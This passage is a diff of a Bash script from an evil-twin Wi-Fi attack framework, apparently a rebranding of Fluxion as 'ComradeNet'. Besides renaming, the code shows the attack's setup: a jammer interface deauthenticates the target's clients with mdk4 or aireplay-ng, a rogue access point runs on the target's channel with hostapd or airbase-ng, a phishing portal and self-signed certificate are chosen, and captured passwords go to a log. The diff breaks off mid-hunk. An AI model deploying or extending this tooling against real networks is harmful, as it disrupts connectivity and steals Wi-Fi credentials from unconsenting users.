@@ -5,13 +5,13 @@
 # ============================================================ #
 CaptivePortalState="Not Ready"
 
-CaptivePortalPassLog="$FLUXIONPath/attacks/Captive Portal/pwdlog"
-CaptivePortalNetLog="$FLUXIONPath/attacks/Captive Portal/netlog"
+CaptivePortalPassLog="$COMRADENETPath/attacks/Captive Portal/pwdlog"
+CaptivePortalNetLog="$COMRADENETPath/attacks/Captive Portal/netlog"
 
 # kea-dhcp4's memfile lease backend refuses any lease-database path outside
 # /var/lib/kea (hardcoded restriction, also the only path the distro's
 # kea-dhcp4 AppArmor profile grants write access to), so the lease file
-# can't live under FLUXIONWorkspacePath like the rest of the attack's state.
+# can't live under COMRADENETWorkspacePath like the rest of the attack's state.
 CaptivePortalKeaLeases="/var/lib/kea/kea-leases4.csv"
 
 # ============= < Virtual Network Configuration > ============ #
@@ -32,8 +32,8 @@ captive_portal_unset_jammer_interface() {
     return 1
   fi
 
-  # Deallocate the interface from FluxionInterfaces so it can be reused.
-  fluxion_deallocate_interface "$CaptivePortalJammerInterface" 2>/dev/null
+  # Deallocate the interface from ComradeNetInterfaces so it can be reused.
+  comradenet_deallocate_interface "$CaptivePortalJammerInterface" 2>/dev/null
 
   CaptivePortalJammerInterface=""
   CaptivePortalJammerInterfaceOriginal=""
@@ -50,30 +50,30 @@ captive_portal_set_jammer_interface() {
   if [ "$CaptivePortalJammerInterface" ]; then return 0; fi
 
   if [ ! "$CaptivePortalJammerInterfaceOriginal" ]; then
-    echo "Running get jammer interface." >> $FLUXIONOutputDevice
-    if [ "$FLUXIONJammerInterface" ]; then
-      FluxionInterfaceSelected="$FLUXIONJammerInterface"
-    elif ! fluxion_get_interface attack_targetting_interfaces \
+    echo "Running get jammer interface." >> $COMRADENETOutputDevice
+    if [ "$COMRADENETJammerInterface" ]; then
+      ComradeNetInterfaceSelected="$COMRADENETJammerInterface"
+    elif ! comradenet_get_interface attack_targetting_interfaces \
       "$CaptivePortalJammerInterfaceQuery"; then
-      echo "Failed to get jammer interface" >> $FLUXIONOutputDevice
+      echo "Failed to get jammer interface" >> $COMRADENETOutputDevice
       return 1
     fi
-    CaptivePortalJammerInterfaceOriginal=$FluxionInterfaceSelected
+    CaptivePortalJammerInterfaceOriginal=$ComradeNetInterfaceSelected
   fi
 
   local selectedInterface=$CaptivePortalJammerInterfaceOriginal
 
-  if ! fluxion_allocate_interface $selectedInterface; then
-    echo "Failed to allocate jammer interface" >> $FLUXIONOutputDevice
+  if ! comradenet_allocate_interface $selectedInterface; then
+    echo "Failed to allocate jammer interface" >> $COMRADENETOutputDevice
     return 2
   fi
 
-  echo "Succeeded get jammer interface." >> $FLUXIONOutputDevice
+  echo "Succeeded get jammer interface." >> $COMRADENETOutputDevice
   # Get the actual interface to use (renamed or original)
   if interface_is_real "$selectedInterface"; then
     CaptivePortalJammerInterface="$selectedInterface"
   else
-    CaptivePortalJammerInterface=${FluxionInterfaces[$selectedInterface]}
+    CaptivePortalJammerInterface=${ComradeNetInterfaces[$selectedInterface]}
   fi
 }
 
@@ -95,13 +95,13 @@ captive_portal_unset_ap_interface() {
   if [[ "$CaptivePortalAccessPointInterface" == *v ]]; then
     if [ -n "$CaptivePortalAccessPointInterface" ] && interface_physical "$CaptivePortalAccessPointInterface"; then
       if ! iw dev "$CaptivePortalAccessPointInterface" del \
-        &>> $FLUXIONOutputDevice; then
-        echo "Warning: Unable to remove virtual interface $CaptivePortalAccessPointInterface" >> $FLUXIONOutputDevice
+        &>> $COMRADENETOutputDevice; then
+        echo "Warning: Unable to remove virtual interface $CaptivePortalAccessPointInterface" >> $COMRADENETOutputDevice
       fi
     fi
   else
-    # Non-virtual: deallocate the interface from FluxionInterfaces so it can be reused.
-    fluxion_deallocate_interface "$CaptivePortalAccessPointInterface" 2>/dev/null
+    # Non-virtual: deallocate the interface from ComradeNetInterfaces so it can be reused.
+    comradenet_deallocate_interface "$CaptivePortalAccessPointInterface" 2>/dev/null
   fi
 
   CaptivePortalAccessPointInterface=""
@@ -112,42 +112,42 @@ captive_portal_set_ap_interface() {
   if [ "$CaptivePortalAccessPointInterface" ]; then return 0; fi
 
   if [ ! "$CaptivePortalAccessPointInterfaceOriginal" ]; then
-    echo "Running get ap interface." >> $FLUXIONOutputDevice
-    if [ "$FLUXIONAPInterface" ]; then
-      FluxionInterfaceSelected="$FLUXIONAPInterface"
-    elif [ "$FLUXIONPortalInterface" ]; then
+    echo "Running get ap interface." >> $COMRADENETOutputDevice
+    if [ "$COMRADENETAPInterface" ]; then
+      ComradeNetInterfaceSelected="$COMRADENETAPInterface"
+    elif [ "$COMRADENETPortalInterface" ]; then
       # Interface picked before the attack menu for the fake access point.
-      FluxionInterfaceSelected="$FLUXIONPortalInterface"
-    elif ! fluxion_get_interface captive_portal_ap_interfaces \
+      ComradeNetInterfaceSelected="$COMRADENETPortalInterface"
+    elif ! comradenet_get_interface captive_portal_ap_interfaces \
       "$CaptivePortalAccessPointInterfaceQuery"; then
-      echo "Failed to get ap interface" >> $FLUXIONOutputDevice
+      echo "Failed to get ap interface" >> $COMRADENETOutputDevice
       return 1
     fi
-    CaptivePortalAccessPointInterfaceOriginal=$FluxionInterfaceSelected
+    CaptivePortalAccessPointInterfaceOriginal=$ComradeNetInterfaceSelected
   fi
 
   local selectedInterface=$CaptivePortalAccessPointInterfaceOriginal
 
-  if ! fluxion_allocate_interface $selectedInterface; then
-    echo "Failed to allocate ap interface" >> $FLUXIONOutputDevice
+  if ! comradenet_allocate_interface $selectedInterface; then
+    echo "Failed to allocate ap interface" >> $COMRADENETOutputDevice
     return 2
   fi
 
-  echo "Succeeded get ap interface." >> $FLUXIONOutputDevice
+  echo "Succeeded get ap interface." >> $COMRADENETOutputDevice
   # Get the actual interface to use (renamed or original)
   if interface_is_real "$selectedInterface"; then
     CaptivePortalAccessPointInterface="$selectedInterface"
   else
-    CaptivePortalAccessPointInterface=${FluxionInterfaces[$selectedInterface]}
+    CaptivePortalAccessPointInterface=${ComradeNetInterfaces[$selectedInterface]}
   fi
 
   # If interfaces are the same, we need an independent virtual interface.
   if [ "$CaptivePortalAccessPointInterface" = \
     "$CaptivePortalJammerInterface" ]; then
-    # TODO: Make fluxion's interface services manage virtual interfaces.
-    # Have fluxion_get_interface return a virutal interface if the primary
+    # TODO: Make comradenet's interface services manage virtual interfaces.
+    # Have comradenet_get_interface return a virutal interface if the primary
     # interface is in used by something else (virtual reservation?).
-    echo "Virtual interface required, attempting." >> $FLUXIONOutputDevice
+    echo "Virtual interface required, attempting." >> $COMRADENETOutputDevice
     # Use the renamed interface (the key that maps to original), not the original
     local physicalInterface="$selectedInterface"
     if ! interface_is_real "$selectedInterface"; then
@@ -156,12 +156,12 @@ captive_portal_set_ap_interface() {
     fi
     if ! iw dev "$physicalInterface" interface \
       add "${physicalInterface}v" type managed \
-      2>> $FLUXIONOutputDevice; then
-      echo -e "$FLUXIONVLine $CaptivePortalCannotStartInterfaceError"
+      2>> $COMRADENETOutputDevice; then
+      echo -e "$COMRADENETVLine $CaptivePortalCannotStartInterfaceError"
       sleep 5
       return 2
     fi
-    echo "Virtual interface created successfully." >> $FLUXIONOutputDevice
+    echo "Virtual interface created successfully." >> $COMRADENETOutputDevice
 
     # Keep NetworkManager off the freshly created virtual interface. The
     # virtual AP interface shares a single radio (phy) with the jammer's
@@ -171,9 +171,9 @@ captive_portal_set_ap_interface() {
     # until the AP service brings it up on its own channel.
     if [ -x "$(command -v nmcli)" ]; then
       nmcli device set "${physicalInterface}v" managed no \
-        &>> $FLUXIONOutputDevice
+        &>> $COMRADENETOutputDevice
     fi
-    ip link set "${physicalInterface}v" down &>> $FLUXIONOutputDevice
+    ip link set "${physicalInterface}v" down &>> $COMRADENETOutputDevice
 
     CaptivePortalAccessPointInterface=${physicalInterface}v
   fi
@@ -206,7 +206,7 @@ captive_portal_unset_ap_channel() {
   CaptivePortalAccessPointChannel=""
 
   # Since we auto-select when on auto, trigger the undo-chain.
-  if [ "$FLUXIONAuto" ]; then return 2; fi
+  if [ "$COMRADENETAuto" ]; then return 2; fi
 }
 
 # Lets the operator run the rogue access point on a different channel (and
@@ -219,8 +219,8 @@ captive_portal_set_ap_channel() {
   captive_portal_unset_ap_channel
 
   # Auto mode: honor --ap-channel, otherwise mirror the target's channel.
-  if [ "$FLUXIONAuto" ]; then
-    local autoChannel="${FLUXIONAPChannel:-$FluxionTargetChannel}"
+  if [ "$COMRADENETAuto" ]; then
+    local autoChannel="${COMRADENETAPChannel:-$ComradeNetTargetChannel}"
 
     # Validate against the AP interface's bands so auto mode fails loudly here
     # (e.g. a 2.4GHz-only card asked to host a 5GHz channel) instead of dying
@@ -228,7 +228,7 @@ captive_portal_set_ap_channel() {
     interface_bands "$CaptivePortalAccessPointInterface" 2>/dev/null
     local autoBands="${InterfaceBands:-unknown}"
     if ! captive_portal_channel_supported "$autoChannel" "$autoBands"; then
-      fluxion_conditional_bail "$CaptivePortalAPChannelUnsupportedAutoError"
+      comradenet_conditional_bail "$CaptivePortalAPChannelUnsupportedAutoError"
       return 2
     fi
 
@@ -243,24 +243,24 @@ captive_portal_set_ap_channel() {
   # returns here instead of aborting the whole step.
   local channelNotice=""
   while true; do
-    fluxion_header
+    comradenet_header
 
-    echo -e "$FLUXIONVLine $CaptivePortalAPChannelQuery"
+    echo -e "$COMRADENETVLine $CaptivePortalAPChannelQuery"
     echo
 
-    fluxion_target_show
+    comradenet_target_show
 
     # A guard (e.g. target band unsupported by the AP interface) leaves a
     # notice here that persists across the screen redraw until resolved.
     if [ "$channelNotice" ]; then
-      echo -e "$FLUXIONVLine $channelNotice"
+      echo -e "$COMRADENETVLine $channelNotice"
       echo
     fi
 
     local choices=(
       "$CaptivePortalAPChannelTargetOption"
       "$CaptivePortalAPChannelCustomOption"
-      "$FLUXIONGeneralBackOption"
+      "$COMRADENETGeneralBackOption"
     )
 
     io_query_choice "" choices[@]
@@ -272,12 +272,12 @@ captive_portal_set_ap_channel() {
         # The AP interface may not support the target's band (e.g. a 2.4GHz-only
         # card against a 5GHz target). Catch it here instead of failing later at
         # hostapd, and steer the user to a custom channel on a supported band.
-        if ! captive_portal_channel_supported "$FluxionTargetChannel" "$apBands"; then
+        if ! captive_portal_channel_supported "$ComradeNetTargetChannel" "$apBands"; then
           channelNotice="$CaptivePortalAPChannelUnsupportedWarning"
           continue
         fi
         channelNotice=""
-        CaptivePortalAccessPointChannel="$FluxionTargetChannel"
+        CaptivePortalAccessPointChannel="$ComradeNetTargetChannel"
         break
         ;;
       "$CaptivePortalAPChannelCustomOption")
@@ -287,27 +287,27 @@ captive_portal_set_ap_channel() {
         while [ ! "$customChannel" ]; do
           # Redraw a clean screen on every attempt so this prompt matches the
           # rest of the interface (header + target block + input examples).
-          fluxion_header
+          comradenet_header
 
-          echo -e "$FLUXIONVLine $CaptivePortalAPChannelQuery"
+          echo -e "$COMRADENETVLine $CaptivePortalAPChannelQuery"
           echo
 
-          fluxion_target_show
+          comradenet_target_show
 
-          echo -e "$FLUXIONVLine $CaptivePortalAPChannelCustomNotice"
+          echo -e "$COMRADENETVLine $CaptivePortalAPChannelCustomNotice"
           echo
           echo -e "     $CaptivePortalAPChannelExampleTip ${CBlu}6$CClr, ${CBlu}11$CClr (2.4GHz)"
           echo -e "     $CaptivePortalAPChannelExampleTip ${CBlu}36$CClr, ${CBlu}149$CClr (5GHz)"
           echo -e "     $CaptivePortalAPChannelBandsTip $CClr$apBands"
-          echo -e "${CSRed}[${CSYel}0${CSRed}]${CClr} $FLUXIONGeneralBackOption"
+          echo -e "${CSRed}[${CSYel}0${CSRed}]${CClr} $COMRADENETGeneralBackOption"
           echo
 
           if [ "$channelError" ]; then
-            echo -e "$FLUXIONVLine $CaptivePortalAPChannelInvalidError"
+            echo -e "$COMRADENETVLine $CaptivePortalAPChannelInvalidError"
             echo
           fi
 
-          echo -ne "$FLUXIONPrompt"
+          echo -ne "$COMRADENETPrompt"
           read customChannel
 
           # 0 returns to the channel-option menu above.
@@ -331,7 +331,7 @@ captive_portal_set_ap_channel() {
         CaptivePortalAccessPointChannel="$customChannel"
         break
         ;;
-      "$FLUXIONGeneralBackOption")
+      "$COMRADENETGeneralBackOption")
         captive_portal_unset_ap_channel
         return -1
         ;;
@@ -344,7 +344,7 @@ captive_portal_set_ap_channel() {
 
   # Warn when the chosen band differs from the target's while the jammer and
   # access point share a single radio, which cannot cover both at once.
-  local targetChannel=$(echo "$FluxionTargetChannel" | grep -oE '[0-9]+' | head -1)
+  local targetChannel=$(echo "$ComradeNetTargetChannel" | grep -oE '[0-9]+' | head -1)
   local apChannel=$(echo "$CaptivePortalAccessPointChannel" | grep -oE '[0-9]+' | head -1)
   local targetIs5=0 apIs5=0
   [ "$targetChannel" -gt 14 ] 2>/dev/null && targetIs5=1
@@ -355,7 +355,7 @@ captive_portal_set_ap_channel() {
     interface_physical "$CaptivePortalJammerInterface"
     local jammerPhysical="$InterfacePhysical"
     if [ "$apPhysical" ] && [ "$apPhysical" = "$jammerPhysical" ]; then
-      echo -e "$FLUXIONVLine $CaptivePortalAPChannelSharedRadioWarning"
+      echo -e "$COMRADENETVLine $CaptivePortalAPChannelSharedRadioWarning"
       sleep 5
     fi
   fi
@@ -368,7 +368,7 @@ function captive_portal_unset_deauth_method() {
   option_deauth=""
 
   # Since we're auto-selecting when on auto, trigger undo-chain.
-  if [ "$FLUXIONAuto" ]; then return 2; fi
+  if [ "$COMRADENETAuto" ]; then return 2; fi
 }
 
 function captive_portal_set_deauth_method() {
@@ -382,20 +382,20 @@ function captive_portal_set_deauth_method() {
 
   captive_portal_unset_deauth_method
 
-  if [ "$FLUXIONAuto" ]; then
-    if [ "$FLUXIONDeauthMethod" = "mdk4" ]; then
+  if [ "$COMRADENETAuto" ]; then
+    if [ "$COMRADENETDeauthMethod" = "mdk4" ]; then
       option_deauth=1
     else
       option_deauth=2  # Default to aireplay-ng in auto mode until mdk4's traffic-wait issue is fixed upstream.
     fi
-    echo -e "$FLUXIONVLine Auto-selected deauthentication method: $([ "$option_deauth" = 1 ] && echo mdk4 || echo aireplay-ng)"
+    echo -e "$COMRADENETVLine Auto-selected deauthentication method: $([ "$option_deauth" = 1 ] && echo mdk4 || echo aireplay-ng)"
   else
-    fluxion_header
+    comradenet_header
 
-    echo -e "$FLUXIONVLine ${CClr}Select a method of deauthentication\n${CClr}"
+    echo -e "$COMRADENETVLine ${CClr}Select a method of deauthentication\n${CClr}"
     echo -e "${CSRed}[${CSYel}1${CSRed}]${CClr} mdk4${CClr}"
     echo -e "${CSRed}[${CSYel}2${CSRed}]${CClr} aireplay${CClr}"
-    read -p $'\e[0;31m[\e[1;34mfluxion\e[1;33m@\e[1;37m'"$HOSTNAME"$'\e[0;31m]\e[0;31m-\e[0;31m[\e[1;33m~\e[0;31m] \e[0m' option_deauth
+    read -p $'\e[0;31m[\e[1;34mcomradenet\e[1;33m@\e[1;37m'"$HOSTNAME"$'\e[0;31m]\e[0;31m-\e[0;31m[\e[1;33m~\e[0;31m] \e[0m' option_deauth
   fi
 
   CaptivePortalJammerType="$option_deauth"
@@ -405,7 +405,7 @@ function captive_portal_unset_deauth_target() {
   # Drop the cached client-scan result so the next time we land on the
   # deauth-target step (e.g. after going back and re-picking an interface)
   # the station scan runs again instead of reusing stale results.
-  FluxionTargetClientsScanned=""
+  ComradeNetTargetClientsScanned=""
 
   if [ ! "$CaptivePortalTargetClients" ]; then return 1; fi
   CaptivePortalTargetClients=""
@@ -416,15 +416,15 @@ function captive_portal_set_deauth_target() {
 
   captive_portal_unset_deauth_target
 
-  if [ "$FLUXIONAuto" ] || ! interface_is_wireless "$CaptivePortalJammerInterface"; then
+  if [ "$COMRADENETAuto" ] || ! interface_is_wireless "$CaptivePortalJammerInterface"; then
     CaptivePortalTargetClients="broadcast"
     return 0
   fi
 
-  if [ "$FluxionTargetClientsScanned" != "${FluxionTargetMAC^^}:$FluxionTargetChannel" ]; then
-    echo -e "$FLUXIONVLine $FLUXIONStartingScannerNotice"
-    fluxion_target_scan_clients \
-      "$CaptivePortalJammerInterface" "$FluxionTargetMAC" "$FluxionTargetChannel"
+  if [ "$ComradeNetTargetClientsScanned" != "${ComradeNetTargetMAC^^}:$ComradeNetTargetChannel" ]; then
+    echo -e "$COMRADENETVLine $COMRADENETStartingScannerNotice"
+    comradenet_target_scan_clients \
+      "$CaptivePortalJammerInterface" "$ComradeNetTargetMAC" "$ComradeNetTargetChannel"
   fi
 
   local broadcastCapable=0
@@ -433,7 +433,7 @@ function captive_portal_set_deauth_target() {
   fi
 
   local selectedClients
-  if ! fluxion_target_select_clients selectedClients "$broadcastCapable"; then
+  if ! comradenet_target_select_clients selectedClients "$broadcastCapable"; then
     return 1
   fi
   CaptivePortalTargetClients="${selectedClients:-broadcast}"
@@ -445,7 +445,7 @@ function captive_portal_unset_ap_service() {
   CaptivePortalAPService=""
 
   # Since we're auto-selecting when on auto, trigger undo-chain.
-  if [ "$FLUXIONAuto" ]; then return 2; fi
+  if [ "$COMRADENETAuto" ]; then return 2; fi
 
   if ! interface_is_wireless "$CaptivePortalAccessPointInterface"; then
     return 3;
@@ -456,7 +456,7 @@ function captive_portal_set_ap_service() {
   if [ "$CaptivePortalAPService" ]; then
     if ! type -t ap_service_start &> /dev/null; then
       # AP Service: Load the service's helper routines.
-      source "$FLUXIONLibPath/ap/$CaptivePortalAPService.sh"
+      source "$COMRADENETLibPath/ap/$CaptivePortalAPService.sh"
     fi
     return 0
   fi
@@ -466,11 +466,11 @@ function captive_portal_set_ap_service() {
 
   captive_portal_unset_ap_service
 
-  local -r CaptivePortalAPChannelEffective="${CaptivePortalAccessPointChannel:-$FluxionTargetChannel}"
+  local -r CaptivePortalAPChannelEffective="${CaptivePortalAccessPointChannel:-$ComradeNetTargetChannel}"
 
-  if [ "$FLUXIONAuto" ]; then
-    if [ "$FLUXIONAPService" ]; then
-      CaptivePortalAPService="$FLUXIONAPService"
+  if [ "$COMRADENETAuto" ]; then
+    if [ "$COMRADENETAPService" ]; then
+      CaptivePortalAPService="$COMRADENETAPService"
     # DFS channels (52-64, 100-144) require airbase-ng since hostapd
     # needs driver CAC/radar support which USB adapters lack. The check
     # uses the rogue AP's channel, which may differ from the target's.
@@ -481,18 +481,18 @@ function captive_portal_set_ap_service() {
       CaptivePortalAPService="hostapd"
     fi
   else
-    fluxion_header
+    comradenet_header
 
-    echo -e "$FLUXIONVLine $CaptivePortalAPServiceQuery"
+    echo -e "$COMRADENETVLine $CaptivePortalAPServiceQuery"
     echo
 
 
-    fluxion_target_show
+    comradenet_target_show
 
     local choices=(
       "$CaptivePortalAPServiceHostapdOption"
       "$CaptivePortalAPServiceAirbaseOption"
-      "$FLUXIONGeneralBackOption"
+      "$COMRADENETGeneralBackOption"
     )
     io_query_choice "" choices[@]
 
@@ -503,26 +503,26 @@ function captive_portal_set_ap_service() {
         CaptivePortalAPService="hostapd" ;;
       "$CaptivePortalAPServiceAirbaseOption")
         CaptivePortalAPService="airbase-ng" ;;
-      "$FLUXIONGeneralBackOption")
+      "$COMRADENETGeneralBackOption")
         return 1
         ;;
     *)
-      fluxion_conditional_bail "Invalid AP service selected!"
+      comradenet_conditional_bail "Invalid AP service selected!"
       return 1
       ;;
     esac
   fi
 
   # AP Service: Load the service's helper routines.
-  source "$FLUXIONLibPath/ap/$CaptivePortalAPService.sh"
+  source "$COMRADENETLibPath/ap/$CaptivePortalAPService.sh"
 }
 
 captive_portal_run_certificate_generator() {
-  fluxion_window_open "" \
+  comradenet_window_open "" \
     "Generating Self-Signed SSL Certificate" "" "#000000" "#CCCCCC" \
-    "openssl req -subj '/CN=captive.gateway.lan/O=CaptivePortal/OU=Networking/C=US' -new -newkey rsa:2048 -days 365 -nodes -x509 -keyout \"$FLUXIONWorkspacePath/server.pem\" -out \"$FLUXIONWorkspacePath/server.pem\""
+    "openssl req -subj '/CN=captive.gateway.lan/O=CaptivePortal/OU=Networking/C=US' -new -newkey rsa:2048 -days 365 -nodes -x509 -keyout \"$COMRADENETWorkspacePath/server.pem\" -out \"$COMRADENETWorkspacePath/server.pem\""
     # Details -> https://www.openssl.org/docs/manmaster/apps/openssl.html
-  chmod 400 "$FLUXIONWorkspacePath/server.pem"
+  chmod 400 "$COMRADENETWorkspacePath/server.pem"
 }
 
 captive_portal_unset_certificate() {
@@ -530,11 +530,11 @@ captive_portal_unset_certificate() {
   # WARNING: The server configuration depends on whether the certificate
   # file exists and is positioned in the proper location. The check above
   # could unsynchronize with the certificate file if we're not careful!
-  sandbox_remove_workfile "$FLUXIONWorkspacePath/server.pem"
+  sandbox_remove_workfile "$COMRADENETWorkspacePath/server.pem"
   CaptivePortalSSL=""
 
   # Since we're auto-selecting when on auto, trigger undo-chain.
-  if [ "$FLUXIONAuto" ]; then return 2; fi
+  if [ "$COMRADENETAuto" ]; then return 2; fi
 }
 
 # Create Self-Signed SSL Certificate
@@ -542,9 +542,9 @@ captive_portal_set_certificate() {
   if [ \
       "$CaptivePortalSSL" = "disabled" -o \
       "$CaptivePortalSSL" = "enabled" -a \
-      -f "$FLUXIONWorkspacePath/server.pem" ]; then
+      -f "$COMRADENETWorkspacePath/server.pem" ]; then
     echo "Captive Portal SSL mode already set to $CaptivePortalSSL!" \
-      >> $FLUXIONOutputDevice
+      >> $COMRADENETOutputDevice
     return 0
   fi
 
@@ -555,19 +555,19 @@ captive_portal_set_certificate() {
 
   captive_portal_unset_certificate
 
-  # Check existance of ssl certificate within fluxion with file size > 0
-  # If user-supplied (fancy) certificate exists, copy it to fluxspace.
+  # Check existance of ssl certificate within comradenet with file size > 0
+  # If user-supplied (fancy) certificate exists, copy it to comradenet.
   if [ \
-    -f "$FLUXIONPath/attacks/Captive Portal/certificate/server.pem" -a \
-    -s "$FLUXIONPath/attacks/Captive Portal/certificate/server.pem" \
+    -f "$COMRADENETPath/attacks/Captive Portal/certificate/server.pem" -a \
+    -s "$COMRADENETPath/attacks/Captive Portal/certificate/server.pem" \
     ]; then
-    cp "$FLUXIONPath/attacks/Captive Portal/certificate/server.pem" \
-      "$FLUXIONWorkspacePath/server.pem"
+    cp "$COMRADENETPath/attacks/Captive Portal/certificate/server.pem" \
+      "$COMRADENETWorkspacePath/server.pem"
 
     CaptivePortalSSL="enabled" # Enabled if sourcing user certificate
 
     echo "Captive Portal certificate was user supplied, skipping query!" \
-      >> $FLUXIONOutputDevice
+      >> $COMRADENETOutputDevice
     return 0
   fi
 
@@ -575,7 +575,7 @@ captive_portal_set_certificate() {
   # Check if we're restoring and we need to re-create certificate.
   if [ "$restoring" ]; then
     if ! captive_portal_run_certificate_generator; then
-      fluxion_conditional_bail "cert-gen failed!"
+      comradenet_conditional_bail "cert-gen failed!"
       return 2
     fi
     CaptivePortalSSL="enabled"
@@ -583,14 +583,14 @@ captive_portal_set_certificate() {
   fi
 
 
-  if [ "$FLUXIONAuto" ]; then
+  if [ "$COMRADENETAuto" ]; then
     CaptivePortalSSL="disabled"
   else
     local choices=(
       "$CaptivePortalCertificateSourceGenerateOption"
       "$CaptivePortalCertificateSourceRescanOption"
       "$CaptivePortalCertificateSourceDisabledOption"
-      "$FLUXIONGeneralBackOption"
+      "$COMRADENETGeneralBackOption"
     )
 
     io_query_choice "$CaptivePortalCertificateSourceQuery" choices[@]
@@ -601,7 +601,7 @@ captive_portal_set_certificate() {
       "$CaptivePortalCertificateSourceGenerateOption")
         # If cert generator fails, gtfo, something broke!
         if ! captive_portal_run_certificate_generator; then
-          fluxion_conditional_bail "cert-gen failed!"
+          comradenet_conditional_bail "cert-gen failed!"
           return 2
         fi
         CaptivePortalSSL="enabled"
@@ -616,11 +616,11 @@ captive_portal_set_certificate() {
         CaptivePortalSSL="disabled"
         ;;
 
-      "$FLUXIONGeneralBackOption")
+      "$COMRADENETGeneralBackOption")
         return 1
         ;;
       *)
-        fluxion_conditional_bail "Unknown cert-gen option!"
+        comradenet_conditional_bail "Unknown cert-gen option!"
         return 2
         ;;
     esac
@@ -632,7 +632,7 @@ captive_portal_unset_connectivity() {
   CaptivePortalConnectivity=""
 
   # Since we're auto-selecting when on auto, trigger undo-chain.
-  if [ "$FLUXIONAuto" ]; then return 2; fi
+  if [ "$COMRADENETAuto" ]; then return 2; fi
 }
 
 captive_portal_set_connectivity() {
@@ -640,13 +640,13 @@ captive_portal_set_connectivity() {
 
   captive_portal_unset_connectivity
 
-  if [ "$FLUXIONAuto" ]; then
+  if [ "$COMRADENETAuto" ]; then
     CaptivePortalConnectivity="disconnected"
   else
     local choices=(
       "$CaptivePortalConnectivityDisconnectedOption"
       "$CaptivePortalConnectivityEmulatedOption"
-      "$FLUXIONGeneralBackOption"
+      "$COMRADENETGeneralBackOption"
     )
     io_query_choice "$CaptivePortalConnectivityQuery" choices[@]
 
@@ -655,11 +655,11 @@ captive_portal_set_connectivity() {
         CaptivePortalConnectivity="disconnected" ;;
       "$CaptivePortalConnectivityEmulatedOption")
         CaptivePortalConnectivity="emulated" ;;
-      "$FLUXIONGeneralBackOption")
+      "$COMRADENETGeneralBackOption")
         return 1
         ;;
       *)
-        fluxion_conditional_bail "Unknown connectivity option!"
+        comradenet_conditional_bail "Unknown connectivity option!"
         return 2
         ;;
     esac
@@ -672,7 +672,7 @@ captive_portal_unset_user_interface() {
 }
 
 captive_portal_set_user_interface() {
-  local -r attackPath="$FLUXIONPath/attacks/Captive Portal"
+  local -r attackPath="$COMRADENETPath/attacks/Captive Portal"
 
   # Skip setting UI if one is selected and is a custom or a generic portal.
   if [ "$CaptivePortalUserInterface" != "" ] && [ \
@@ -683,7 +683,7 @@ captive_portal_set_user_interface() {
 
   captive_portal_unset_user_interface
 
-  if [ "$FLUXIONAuto" ]; then
+  if [ "$COMRADENETAuto" ]; then
     # Auto mode: use generic English portal.
     if [ -f "$attackPath/generic/languages/English.lang" ]; then
       CaptivePortalUserInterface="English"
@@ -695,35 +695,35 @@ captive_portal_set_user_interface() {
   local sites=()
 
   # Attempt adding generic portals only if the directory exists.
-  if [ -d "$FLUXIONPath/attacks/Captive Portal/generic/languages" ]; then
+  if [ -d "$COMRADENETPath/attacks/Captive Portal/generic/languages" ]; then
     # Normalize the names of the generic portals for presentation.
-    for site in "$FLUXIONPath/attacks/Captive Portal/generic/languages/"*.lang; do
+    for site in "$COMRADENETPath/attacks/Captive Portal/generic/languages/"*.lang; do
       sites+=("${CaptivePortalGenericInterfaceOption}_$(basename "${site%.lang}")")
     done
   fi
 
   # Attempt adding custom portals only if the directory exists.
-  if [ -d "$FLUXIONPath/attacks/Captive Portal/sites" ]; then
+  if [ -d "$COMRADENETPath/attacks/Captive Portal/sites" ]; then
     # Retrieve available portal sites and strip the .portal extension.
-    for site in "$FLUXIONPath/attacks/Captive Portal/sites/"*.portal; do
+    for site in "$COMRADENETPath/attacks/Captive Portal/sites/"*.portal; do
       sites+=("$(basename "${site%.portal}")")
     done
   fi
 
-  local sitesIdentifier=("${sites[@]/_*/}" "$FLUXIONGeneralBackOption")
+  local sitesIdentifier=("${sites[@]/_*/}" "$COMRADENETGeneralBackOption")
   local sitesLanguage=("${sites[@]/*_/}")
 
   format_center_dynamic "$CRed[$CYel%02d$CRed]$CClr %-44b $CBlu%10s$CClr"
   local queryFieldOptionsFormat=$FormatCenterDynamic
 
-  fluxion_header
+  comradenet_header
 
-  echo -e "$FLUXIONVLine $CaptivePortalUIQuery"
+  echo -e "$COMRADENETVLine $CaptivePortalUIQuery"
 
   echo
 
-  fluxion_target_show "$FluxionTargetSSID" "$FluxionTargetEncryption" \
-    "$FluxionTargetChannel" "$FluxionTargetMAC" "$FluxionTargetMaker"
+  comradenet_target_show "$ComradeNetTargetSSID" "$ComradeNetTargetEncryption" \
+    "$ComradeNetTargetChannel" "$ComradeNetTargetMAC" "$ComradeNetTargetMaker"
 
   io_query_format_fields "" "$queryFieldOptionsFormat\n" \
     sitesIdentifier[@] sitesLanguage[@]
@@ -737,10 +737,10 @@ captive_portal_set_user_interface() {
   case "$site" in
     "$CaptivePortalGenericInterfaceOption")
       CaptivePortalUserInterface=$siteLanguage
-    #  source "$FLUXIONPath/attacks/Captive Portal/generic/languages/$siteLanguage.lang"
+    #  source "$COMRADENETPath/attacks/Captive Portal/generic/languages/$siteLanguage.lang"
     #  captive_portal_generic
       ;;
-    "$FLUXIONGeneralBackOption")
+    "$COMRADENETGeneralBackOption")
       captive_portal_unset_user_interface
       return 1
       ;;
@@ -752,9 +752,9 @@ captive_portal_set_user_interface() {
 
 
 captive_portal_get_client_IP() {
-  if [ -f "$CaptivePortalPassLog/$FluxionTargetSSIDClean-$FluxionTargetMAC-IP.log" ]; then
+  if [ -f "$CaptivePortalPassLog/$ComradeNetTargetSSIDClean-$ComradeNetTargetMAC-IP.log" ]; then
     MatchedClientIP=$(
-      cat "$CaptivePortalPassLog/$FluxionTargetSSIDClean-$FluxionTargetMAC-IP.log" | \
+      cat "$CaptivePortalPassLog/$ComradeNetTargetSSIDClean-$ComradeNetTargetMAC-IP.log" | \
         sed '/^\s*$/d' | tail -n 1 | head -n 1
     )
   else
@@ -765,7 +765,7 @@ captive_portal_get_client_IP() {
 }
 
 captive_portal_get_IP_MAC() {
-  if [ -f "$CaptivePortalPassLog/$FluxionTargetSSIDClean-$FluxionTargetMAC-IP.log" ] && \
+  if [ -f "$CaptivePortalPassLog/$ComradeNetTargetSSIDClean-$ComradeNetTargetMAC-IP.log" ] && \
     [ "$(captive_portal_get_client_IP)" != "" ] && \
     [ -f "$CaptivePortalKeaLeases" ]; then
     local IP=$(captive_portal_get_client_IP)
@@ -801,13 +801,13 @@ captive_portal_get_MAC_brand() {
 
 captive_portal_unset_attack() {
   sandbox_remove_workfile \
